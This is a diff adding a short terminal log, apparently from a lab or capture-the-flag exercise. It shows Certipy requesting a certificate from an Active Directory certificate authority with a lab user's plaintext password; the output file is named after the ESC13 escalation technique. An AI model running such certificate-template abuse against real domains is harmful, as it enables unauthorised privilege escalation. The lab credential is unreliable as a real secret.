@@ -1,0 +1,10 @@
+$ certipy-ad req -u ranch@kitsune.local -p "R@nch2026!" -dc-ip 10.1.239.67 -target DC01.kitsune.local -target-ip 10.1.239.67 -ca kitsune-DC01-CA -template Kitsune-User -out esc13 -dcom -key-size 4096
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via DCOM
+[*] Request ID is 20
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'ranch@kitsune.local'
+[*] Certificate object SID is 'S-1-5-21-3773590124-4237107295-2360938966-1103'
+[*] Saving certificate and private key to 'esc13.pfx'
+[*] Wrote certificate and private key to 'esc13.pfx'
